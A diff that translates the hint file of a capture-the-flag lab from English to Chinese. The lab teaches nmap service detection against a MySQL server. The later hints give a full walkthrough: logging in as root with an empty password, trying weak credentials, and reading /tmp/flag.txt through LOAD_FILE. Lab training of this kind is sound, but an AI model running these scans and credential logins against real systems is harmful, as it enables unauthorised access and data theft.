@@ -24,27 +24,24 @@ hints:
   - id: 1
     unlock_after_minutes: 0
     text: |
-      ## Understanding Database Service Detection
+      ## 理解数据库服务探测
 
-      In penetration testing, **service detection** is one of the first steps in the
-      reconnaissance phase. Before you can attack or assess a database server, you
-      need to confirm that it exists on the network and identify what service is
-      running on which port.
+      在渗透测试中，**服务探测**是侦察阶段最先进行的步骤之一。在攻击或评估数据库服务器之前，你需要先确认它在网络上存在，并识别出哪个端口上运行着什么服务。
 
-      ### Why Service Detection Matters
+      ### 服务探测为何重要
 
-      Database servers are high-value targets because they often contain:
+      数据库服务器是高价值目标，因为它们通常包含：
 
-      - **Customer data** (names, emails, financial records)
-      - **Authentication credentials** (usernames, password hashes)
-      - **Business-critical information** (transactions, reports)
-      - **Configuration data** that reveals internal architecture
+      - **客户数据**（姓名、邮箱、财务记录）
+      - **身份验证凭据**（用户名、密码哈希）
+      - **业务关键信息**（交易记录、报表）
+      - **暴露内部架构的配置数据**
 
-      ### Common Database Ports
+      ### 常见数据库端口
 
-      Different database services listen on well-known default ports:
+      不同数据库服务监听各自众所周知的默认端口：
 
-      | Database   | Default Port |
+      | 数据库   | 默认端口 |
       |------------|-------------|
       | MySQL      | 3306        |
       | MSSQL      | 1433        |
@@ -52,80 +49,71 @@ hints:
       | Oracle     | 1521        |
       | MongoDB    | 27017       |
 
-      In this lab, the target database server is running on its default port.
-      Your first task is to identify the service and confirm it is accessible
-      from your position on the network.
+      在本靶场中，目标数据库服务器运行在其默认端口上。你的第一个任务是识别该服务，并确认从你在网络中的位置可以访问它。
 
-      ### Key Concept: Port Scanning
+      ### 核心概念：端口扫描
 
-      Port scanning sends specially crafted packets to target ports and analyzes
-      the responses to determine:
+      端口扫描会向目标端口发送特制的数据包，并分析返回的响应，以判断：
 
-      1. Whether a port is **open** (accepting connections)
-      2. What **service** is running on that port
-      3. What **version** of the service is installed
+      1. 端口是否**开放**（接受连接）
+      2. 该端口上运行着什么**服务**
+      3. 安装的是该服务的哪个**版本**
 
-      Start by thinking about which tool is best suited for network service
-      detection in a penetration testing context.
+      首先想一想，在渗透测试场景中，哪种工具最适合进行网络服务探测。
 
   - id: 2
     unlock_after_minutes: 5
     text: |
-      ## Introduction to Nmap for Service Detection
+      ## Nmap 服务探测入门
 
-      **Nmap** (Network Mapper) is the industry-standard tool for network
-      discovery and service detection. It is pre-installed on most penetration
-      testing distributions like Kali Linux.
+      **Nmap**（Network Mapper）是网络发现与服务探测的行业标准工具。在 Kali Linux 等大多数渗透测试发行版中，它已预装。
 
-      ### Basic Nmap Syntax
+      ### Nmap 基本语法
 
       ```bash
       nmap [scan type] [options] <target>
       ```
 
-      ### Key Scan Types
+      ### 主要扫描类型
 
-      | Flag   | Description                        |
+      | 标志   | 说明                        |
       |--------|------------------------------------|
-      | `-sS`  | TCP SYN scan (stealth scan)        |
-      | `-sT`  | TCP connect scan (full handshake)  |
-      | `-sV`  | Version detection scan             |
-      | `-sC`  | Script scan (default scripts)      |
-      | `-sn`  | Ping scan (host discovery only)    |
+      | `-sS`  | TCP SYN 扫描（隐蔽扫描）        |
+      | `-sT`  | TCP connect 扫描（完整握手）  |
+      | `-sV`  | 版本探测扫描             |
+      | `-sC`  | 脚本扫描（默认脚本）      |
+      | `-sn`  | Ping 扫描（仅主机发现）    |
 
-      ### Important Options
+      ### 重要选项
 
-      | Option        | Description                          |
+      | 选项        | 说明                          |
       |---------------|--------------------------------------|
-      | `-p <ports>`  | Specify ports to scan                |
-      | `-p-`         | Scan all 65535 ports                 |
-      | `-A`          | Aggressive scan (OS + version + scripts) |
-      | `-v`          | Verbose output                       |
-      | `--open`      | Show only open ports                 |
+      | `-p <ports>`  | 指定要扫描的端口                |
+      | `-p-`         | 扫描全部 65535 个端口                 |
+      | `-A`          | 激进扫描（操作系统 + 版本 + 脚本） |
+      | `-v`          | 详细输出                       |
+      | `--open`      | 仅显示开放端口                 |
 
-      ### Service Version Detection
+      ### 服务版本探测
 
-      The `-sV` flag is critical for this lab. It probes open ports to
-      determine what service and version is running:
+      `-sV` 标志对本靶场至关重要。它会探测开放端口，以判断运行的是什么服务及其版本：
 
       ```bash
       nmap -sV <target>
       ```
 
-      This sends protocol-specific probes and matches responses against
-      nmap's database of known service signatures.
+      它会发送与协议相关的探测包，并将响应与 nmap 的已知服务特征库进行匹配。
 
-      Think about which port you should focus on for a database service.
+      想一想，针对数据库服务你应该重点关注哪个端口。
 
   - id: 3
     unlock_after_minutes: 10
     text: |
-      ## Practical Service Detection Examples
+      ## 服务探测实战示例
 
-      ### Scanning Specific Ports
+      ### 扫描指定端口
 
-      Rather than scanning all 65535 ports (which takes time), you can target
-      the specific port you expect a database to be running on:
+      与其扫描全部 65535 个端口（很耗时），你可以直接针对预期数据库所在的特定端口：
 
       ```bash
       # Scan a single port
@@ -138,32 +126,32 @@ hints:
       nmap -sV -p 1-10000 <target>
       ```
 
-      ### Understanding Nmap Output
+      ### 理解 Nmap 输出
 
-      When nmap detects a service, the output looks like this:
+      当 nmap 探测到服务时，输出看起来是这样的：
 
       ```
       PORT     STATE SERVICE VERSION
       3306/tcp open  mysql   MySQL 5.7.x
       ```
 
-      The output columns tell you:
-      - **PORT**: The port number and protocol
-      - **STATE**: Whether the port is open, closed, or filtered
-      - **SERVICE**: The identified service name
-      - **VERSION**: The detected version string
+      输出中各列的含义：
+      - **PORT**：端口号与协议
+      - **STATE**：端口是开放、关闭还是被过滤
+      - **SERVICE**：识别出的服务名称
+      - **VERSION**：探测到的版本字符串
 
-      ### Port States Explained
+      ### 端口状态说明
 
-      | State      | Meaning                                    |
+      | 状态      | 含义                                    |
       |------------|--------------------------------------------|
-      | `open`     | Port is accepting connections               |
-      | `closed`   | Port is accessible but no service listening |
-      | `filtered` | Firewall is blocking the probe             |
+      | `open`     | 端口正在接受连接               |
+      | `closed`   | 端口可访问但无服务监听 |
+      | `filtered` | 防火墙正在拦截探测包             |
 
-      ### Combining Flags for Better Results
+      ### 组合标志以获得更好结果
 
-      For more thorough detection, combine flags:
+      要进行更彻底的探测，可组合使用标志：
 
       ```bash
       # Version detection with verbose output
@@ -173,127 +161,114 @@ hints:
       nmap -sV -sC -p 3306 <target>
       ```
 
-      The database in this lab runs on port **3306**, which is the default
-      MySQL port. Focus your scan there.
+      本靶场中的数据库运行在 **3306** 端口上，这是 MySQL 的默认端口。把你的扫描集中在这里。
 
   - id: 4
     unlock_after_minutes: 15
     text: |
-      ## Step-by-Step Workflow for This Lab
+      ## 本靶场操作流程
 
-      Follow these steps to complete the service detection lab:
+      按以下步骤完成服务探测靶场：
 
-      ### Step 1: Identify Your Target
+      ### 步骤 1：确定目标
 
-      Your target is the database server in the lab environment. You should
-      know the target IP address from your lab assignment (it will be on
-      your isolated network).
+      你的目标是靶场环境中的数据库服务器。你应该从靶场任务信息中知道目标 IP 地址（它位于你的隔离网络中）。
 
-      ### Step 2: Perform Initial Port Discovery
+      ### 步骤 2：进行初步端口发现
 
-      Start with a quick scan to see if the database port is open:
+      先用快速扫描查看数据库端口是否开放：
 
       ```bash
       nmap -p 3306 <target>
       ```
 
-      This confirms whether port 3306 is open before doing deeper probing.
+      这会在深入探测之前确认 3306 端口是否开放。
 
-      ### Step 3: Perform Service Version Detection
+      ### 步骤 3：进行服务版本探测
 
-      Once you confirm the port is open, perform version detection:
+      确认端口开放后，进行版本探测：
 
       ```bash
       nmap -sV -p 3306 <target>
       ```
 
-      This will identify the exact service running on port 3306.
+      这会识别出运行在 3306 端口上的确切服务。
 
-      ### Step 4: Gather Additional Information
+      ### 步骤 4：收集更多信息
 
-      For a more comprehensive scan, use default scripts:
+      要做更全面的扫描，可使用默认脚本：
 
       ```bash
       nmap -sV -sC -p 3306 <target>
       ```
 
-      The `-sC` flag runs nmap's default scripts, which can reveal
-      additional information about the database service.
+      `-sC` 标志会运行 nmap 的默认脚本，可能揭示有关该数据库服务的更多信息。
 
-      ### Step 5: Document Findings
+      ### 步骤 5：记录发现
 
-      Record the following from your scan results:
-      - Service name (e.g., mysql)
-      - Version number
-      - Any additional information from scripts
+      从扫描结果中记录以下内容：
+      - 服务名称（例如 mysql）
+      - 版本号
+      - 脚本返回的任何附加信息
 
-      ### Step 6: Retrieve the Flag
+      ### 步骤 6：获取 Flag
 
-      After successfully detecting the service, retrieve the flag file
-      from the target system. The flag is stored at `/tmp/flag.txt` on
-      the database server.
+      成功探测到服务后，从目标系统获取 Flag 文件。Flag 存放在数据库服务器的 `/tmp/flag.txt`。
 
-      Think about how you might access a file on the target once you
-      have confirmed the service is running.
+      想一想：在确认服务正在运行后，你可以怎样访问目标上的文件。
 
   - id: 5
     unlock_after_minutes: 20
     text: |
-      ## Exact Commands for Service Detection
+      ## 服务探测的确切命令
 
-      ### Primary Detection Command
+      ### 主要探测命令
 
-      Run this nmap command against your target:
+      对目标运行这条 nmap 命令：
 
       ```bash
       nmap -sV -p 3306 <target>
       ```
 
-      Replace `<target>` with the actual IP address of the database server
-      in your lab environment.
+      将 `<target>` 替换为靶场环境中数据库服务器的实际 IP 地址。
 
-      ### Enhanced Detection with Scripts
+      ### 使用脚本的增强探测
 
-      For more detailed output:
+      要获得更详细的输出：
 
       ```bash
       nmap -sV -sC -p 3306 <target>
       ```
 
-      ### Full Port Scan Alternative
+      ### 备选方案：全端口扫描
 
-      If you want to discover the service without knowing the port:
+      如果你想在不知道端口的情况下发现服务：
 
       ```bash
       nmap -sV -p- <target>
       ```
 
-      **Note:** A full port scan takes significantly longer but will find
-      services running on non-standard ports.
+      **注意：** 全端口扫描耗时明显更长，但能发现运行在非标准端口上的服务。
 
-      ### Quick Aggressive Scan
+      ### 快速激进扫描
 
-      For maximum information in one command:
+      用一条命令获取最多信息：
 
       ```bash
       nmap -A -p 3306 <target>
       ```
 
-      The `-A` flag enables OS detection, version detection, script
-      scanning, and traceroute all at once.
+      `-A` 标志会一次性启用操作系统探测、版本探测、脚本扫描和路由追踪。
 
-      ### Retrieving the Flag
+      ### 获取 Flag
 
-      The flag for this lab is located at `/tmp/flag.txt` on the target.
-      Once you have confirmed the database service is running, you need
-      to find a way to read that file. Consider:
+      本靶场的 Flag 位于目标上的 `/tmp/flag.txt`。确认数据库服务正在运行后，你需要找到读取该文件的办法。可以考虑：
 
-      - Can you connect to the database service?
-      - Are there any default or weak credentials?
-      - Can the database read local files?
+      - 你能连接到该数据库服务吗？
+      - 是否存在默认凭据或弱凭据？
+      - 数据库能否读取本地文件？
 
-      For this initial detection lab, try connecting to the MySQL service
-      and using its file-reading capabilities:
+      对于这个初步探测靶场，尝试连接 MySQL 服务并利用其读取文件的能力：
 
       ```bash
       mysql --ssl-verify-server-cert=0 -u root --password="" -h <target> -e "SELECT LOAD_FILE('/tmp/flag.txt');"
@@ -302,15 +277,15 @@ hints:
   - id: 6
     unlock_after_minutes: 25
     text: |
-      ## Complete Solution Walkthrough
+      ## 完整解题过程
 
-      ### Step 1: Run Service Detection Scan
+      ### 步骤 1：运行服务探测扫描
 
       ```bash
       nmap -sV -p 3306 <target>
       ```
 
-      **Expected Output:**
+      **预期输出：**
       ```
       Starting Nmap 7.94 ( https://nmap.org )
       Nmap scan report for <target>
@@ -323,15 +298,15 @@ hints:
       Nmap done: 1 IP address (1 host up) scanned in 1.23 seconds
       ```
 
-      This confirms a MySQL database service is running on port 3306.
+      这确认了 3306 端口上运行着 MySQL 数据库服务。
 
-      ### Step 2: Run Script Scan for More Details
+      ### 步骤 2：运行脚本扫描以获取更多细节
 
       ```bash
       nmap -sV -sC -p 3306 <target>
       ```
 
-      **Expected Output:**
+      **预期输出：**
       ```
       PORT     STATE SERVICE VERSION
       3306/tcp open  mysql   MySQL 5.5.5-10.x.x-MariaDB
@@ -345,22 +320,21 @@ hints:
       |_  Salt: ...
       ```
 
-      ### Step 3: Retrieve the Flag
+      ### 步骤 3：获取 Flag
 
-      Connect to the MySQL service and read the flag file:
+      连接 MySQL 服务并读取 Flag 文件：
 
       ```bash
       mysql --ssl-verify-server-cert=0 -u root --password="" -h <target> -e "SELECT LOAD_FILE('/tmp/flag.txt');"
       ```
 
-      If root with no password does not work, try other common credentials.
-      You can also attempt:
+      如果使用无密码的 root 无法登录，可以尝试其他常见凭据。你还可以尝试：
 
       ```bash
       mysql --ssl-verify-server-cert=0 -u root -h <target> -e "SELECT LOAD_FILE('/tmp/flag.txt');"
       ```
 
-      **Expected Output:**
+      **预期输出：**
       ```
       +---------------------------------------------------+
       | LOAD_FILE('/tmp/flag.txt')                         |
@@ -369,15 +343,15 @@ hints:
       +---------------------------------------------------+
       ```
 
-      ### Key Takeaways
+      ### 关键要点
 
-      - **Nmap** with `-sV` is the standard tool for service detection
-      - Database services on default ports are easily discoverable
-      - Port 3306 indicates a MySQL/MariaDB service
-      - Service detection is the first step in database penetration testing
-      - Always document service versions for vulnerability research
+      - 带 `-sV` 的 **Nmap** 是服务探测的标准工具
+      - 运行在默认端口上的数据库服务很容易被发现
+      - 3306 端口说明是 MySQL/MariaDB 服务
+      - 服务探测是数据库渗透测试的第一步
+      - 始终记录服务版本，以便开展漏洞研究
 
-      Submit the flag value you retrieved to complete this lab.
+      提交你获取到的 Flag 值即可完成本靶场。
 
 credentials:
   - username: "sa"
